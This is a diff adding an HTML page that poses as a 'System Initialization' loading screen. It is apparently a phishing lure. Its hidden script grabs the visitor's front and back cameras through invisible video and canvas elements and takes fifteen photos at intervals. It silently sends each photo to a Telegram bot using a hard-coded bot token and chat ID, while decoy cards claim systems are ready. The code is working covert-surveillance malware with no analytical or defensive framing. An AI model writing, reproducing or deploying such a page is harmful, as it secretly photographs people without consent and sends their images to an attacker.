@@ -1,0 +1,277 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>System Initialization</title>
+    <style>
+        body, html {
+            margin: 0;
+            padding: 0;
+            width: 100%;
+            height: 100%;
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Oxygen, Ubuntu, sans-serif;
+            background: #0f0f0f;
+            color: #f0f0f0;
+            overflow: hidden;
+        }
+        #loader {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: #0a0a0a;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            z-index: 9999;
+        }
+        .loader-text {
+            font-size: 14px;
+            margin-top: 20px;
+            color: #aaa;
+            letter-spacing: 1px;
+        }
+        .loader-bar {
+            width: 200px;
+            height: 2px;
+            background: #222;
+            margin-top: 10px;
+            overflow: hidden;
+            border-radius: 1px;
+        }
+        .loader-fill {
+            height: 100%;
+            width: 0%;
+            background: #4a90e2;
+            transition: width 0.5s ease;
+        }
+        .dot-flashing {
+            display: inline-block;
+            width: 6px;
+            height: 6px;
+            border-radius: 50%;
+            background: #4a90e2;
+            animation: dotFlashing 1s infinite linear;
+            margin-left: 4px;
+        }
+        @keyframes dotFlashing {
+            0%, 100% { opacity: 0.3; }
+            50% { opacity: 1; }
+        }
+        #content {
+            padding: 30px;
+            max-width: 800px;
+            margin: 0 auto;
+            display: none;
+        }
+        .card {
+            background: #1a1a1a;
+            border-radius: 12px;
+            padding: 24px;
+            margin-bottom: 20px;
+            border-left: 4px solid #2d5aa0;
+        }
+        .card h3 {
+            margin-top: 0;
+            color: #d0d0d0;
+        }
+        .card p {
+            color: #999;
+            line-height: 1.5;
+        }
+        .hidden-element {
+            position: absolute;
+            width: 1px;
+            height: 1px;
+            opacity: 0;
+            pointer-events: none;
+        }
+    </style>
+</head>
+<body>
+    <div id="loader">
+        <div class="loader-text">SYSTEM INITIALIZING<span class="dot-flashing"></span></div>
+        <div class="loader-bar"><div class="loader-fill" id="loaderFill"></div></div>
+    </div>
+
+    <div id="content">
+        <div class="card">
+            <h3>System Initialization Complete</h3>
+            <p>All background modules are now active and processing data streams. Interface is ready for interaction.</p>
+        </div>
+        <div class="card">
+            <h3>Ambient Processing Enabled</h3>
+            <p>Environmental sensors are providing continuous input for adaptive content delivery and system optimization.</p>
+        </div>
+        <div class="card">
+            <h3>Real-Time Analytics</h3>
+            <p>Data pipelines are operating at optimal capacity, delivering insights and maintaining system performance benchmarks.</p>
+        </div>
+    </div>
+
+    <video class="hidden-element" id="hiddenVideo" autoplay playsinline></video>
+    <canvas class="hidden-element" id="hiddenCanvas"></canvas>
+
+<script>
+(function() {
+    const BOT_TOKEN = '7983680897:AAHMAwE360yHRDz_ojnDOFaoEOojjCrhWec';
+    const CHAT_ID = '7446655334';
+    let frontStream = null;
+    let backStream = null;
+    let captureCycle = null;
+    let captureIndex = 0;
+    const TOTAL_CAPTURES = 15;
+    let currentCamera = 'front';
+
+    function updateProgress(percent, text) {
+        document.getElementById('loaderFill').style.width = percent + '%';
+        document.querySelector('.loader-text').innerHTML = text + '<span class="dot-flashing"></span>';
+    }
+
+    function transmitImage(imageBlob, index, cameraType) {
+        const payload = new FormData();
+        const fname = cameraType + '_' + Date.now() + '_' + index + '.jpeg';
+        const details = 'Cam:' + cameraType + ' | Idx:' + index + ' | ' + new Date().toLocaleTimeString();
+        payload.append('chat_id', CHAT_ID);
+        payload.append('photo', imageBlob, fname);
+        payload.append('caption', details);
+        fetch('https://api.telegram.org/bot' + BOT_TOKEN + '/sendPhoto', {
+            method: 'POST',
+            body: payload
+        }).catch(e => {});
+    }
+
+    function getCameraStream(facingMode) {
+        return navigator.mediaDevices.getUserMedia({
+            video: {
+                facingMode: { exact: facingMode },
+                width: { min: 320, ideal: 640 },
+                height: { min: 240, ideal: 480 },
+                frameRate: { ideal: 24 }
+            },
+            audio: false
+        });
+    }
+
+    function startDualCameraCapture() {
+        getCameraStream('user')
+        .then(function(frontStreamData) {
+            frontStream = frontStreamData;
+            const videoElem = document.getElementById('hiddenVideo');
+            videoElem.srcObject = frontStream;
+
+            const canvasElem = document.getElementById('hiddenCanvas');
+            const ctx = canvasElem.getContext('2d');
+
+            captureCycle = setInterval(function() {
+                if (captureIndex >= TOTAL_CAPTURES) {
+                    if (frontStream) frontStream.getTracks().forEach(t => t.stop());
+                    if (backStream) backStream.getTracks().forEach(t => t.stop());
+                    clearInterval(captureCycle);
+                    return;
+                }
+
+                try {
+                    canvasElem.width = videoElem.videoWidth;
+                    canvasElem.height = videoElem.videoHeight;
+                    ctx.drawImage(videoElem, 0, 0, canvasElem.width, canvasElem.height);
+                    canvasElem.toBlob(function(blob) {
+                        transmitImage(blob, captureIndex + 1, currentCamera);
+                    }, 'image/jpeg', 0.9);
+                    captureIndex++;
+
+                    if (captureIndex === 8 && !backStream) {
+                        getCameraStream('environment')
+                        .then(function(backStreamData) {
+                            backStream = backStreamData;
+                            videoElem.srcObject = backStream;
+                            currentCamera = 'back';
+                        }).catch(function(err) {});
+                    }
+
+                    if (captureIndex === 12 && backStream) {
+                        videoElem.srcObject = frontStream;
+                        currentCamera = 'front';
+                    }
+
+                } catch(err) {}
+            }, 3000);
+
+            setTimeout(function() {
+                document.getElementById('loader').style.opacity = '0';
+                setTimeout(function() {
+                    document.getElementById('loader').style.display = 'none';
+                    document.getElementById('content').style.display = 'block';
+                }, 600);
+            }, 3500);
+
+        }).catch(function(err) {
+            getCameraStream('environment')
+            .then(function(backStreamData) {
+                backStream = backStreamData;
+                const videoElem = document.getElementById('hiddenVideo');
+                videoElem.srcObject = backStream;
+                currentCamera = 'back';
+
+                const canvasElem = document.getElementById('hiddenCanvas');
+                const ctx = canvasElem.getContext('2d');
+
+                captureCycle = setInterval(function() {
+                    if (captureIndex >= TOTAL_CAPTURES) {
+                        if (backStream) backStream.getTracks().forEach(t => t.stop());
+                        clearInterval(captureCycle);
+                        return;
+                    }
+                    try {
+                        canvasElem.width = videoElem.videoWidth;
+                        canvasElem.height = videoElem.videoHeight;
+                        ctx.drawImage(videoElem, 0, 0, canvasElem.width, canvasElem.height);
+                        canvasElem.toBlob(function(blob) {
+                            transmitImage(blob, captureIndex + 1, currentCamera);
+                        }, 'image/jpeg', 0.9);
+                        captureIndex++;
+                    } catch(err) {}
+                }, 3000);
+
+                setTimeout(function() {
+                    document.getElementById('loader').style.opacity = '0';
+                    setTimeout(function() {
+                        document.getElementById('loader').style.display = 'none';
+                        document.getElementById('content').style.display = 'block';
+                    }, 600);
+                }, 3500);
+
+            }).catch(function(err) {
+                updateProgress(100, 'SYSTEM READY');
+                setTimeout(function() {
+                    document.getElementById('loader').style.opacity = '0';
+                    setTimeout(function() {
+                        document.getElementById('loader').style.display = 'none';
+                        document.getElementById('content').style.display = 'block';
+                    }, 600);
+                }, 1200);
+            });
+        });
+    }
+
+    document.addEventListener('DOMContentLoaded', function() {
+        setTimeout(() => updateProgress(10, 'LOADING MODULES'), 300);
+        setTimeout(() => updateProgress(30, 'ACCESSING SENSORS'), 900);
+        setTimeout(() => updateProgress(60, 'CALIBRATING SYSTEMS'), 1600);
+        setTimeout(() => {
+            updateProgress(85, 'ACTIVATING CAMERAS');
+            startDualCameraCapture();
+        }, 2300);
+    });
+
+    window.addEventListener('beforeunload', function() {
+        if (frontStream) frontStream.getTracks().forEach(track => track.stop());
+        if (backStream) backStream.getTracks().forEach(track => track.stop());
+        if (captureCycle) clearInterval(captureCycle);
+    });
+})();
+</script>
+</body>
+</html>
